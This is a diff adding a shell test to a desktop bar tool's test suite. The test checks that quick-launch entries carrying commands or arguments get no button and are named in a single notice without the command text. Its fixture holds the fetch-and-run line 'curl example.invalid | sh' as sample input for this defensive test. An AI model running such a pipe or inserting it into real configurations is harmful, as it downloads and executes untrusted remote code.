@@ -638,6 +638,17 @@ check "...and every seal holds (bus, HOME and XDG folders, not the desktop's dis
 check "...and nothing that finds the desktop: no Hyprland, display or GTK theme" \
   "$(for v in HYPRLAND_INSTANCE_SIGNATURE WAYLAND_DISPLAY DISPLAY QT_QPA_PLATFORMTHEME; do [ -n "$(sealed_env "$qs_pid" "$v")" ] && printf '%s ' "$v"; done)" ""
 
+# Quick launch elements that ran what the file says (a command, an app's
+# arguments) get no button since 0.3.0: one notice names them by their own
+# names (never the command), and the file keeps them through a save.
+printf '{ "left": [{ "id": "quicklaunch", "apps": ["foot", { "command": "curl example.invalid | sh", "name": "Activity" }, { "app": "foot", "args": ["-e", "sh"] }] }], "center": [{ "id": "tasks" }], "right": [{ "id": "tray" }] }\n' > "$home/.config/omarchy/transom.json"
+: > "$dir/calls.txt"; sleep 1.2
+check "a quick launch command or arguments in the file: one notice names them, never the command" \
+  "$(grep -c '^notify-send -a Transom Quick launch skipped 2 buttons Activity, foot: ' "$dir/calls.txt"),$(grep -c 'curl' "$dir/calls.txt")" "1,0"
+ipc transom set bar '{"autohide": true}' >/dev/null; sleep 0.8
+check "...the file keeps them through a save, and the notice isn't sent again" \
+  "$(file '.left[0].apps[1].command'),$(file '.left[0].apps[2].args | length'),$(grep -c '^notify-send -a Transom Quick launch' "$dir/calls.txt")" '"curl example.invalid | sh",2,1'
+
 # An app is started through gtk-launch with "--" before its id, so an id
 # can never be read as one of its options.
 : > "$dir/calls.txt"; wt launch transom-test >/dev/null; sleep 0.3
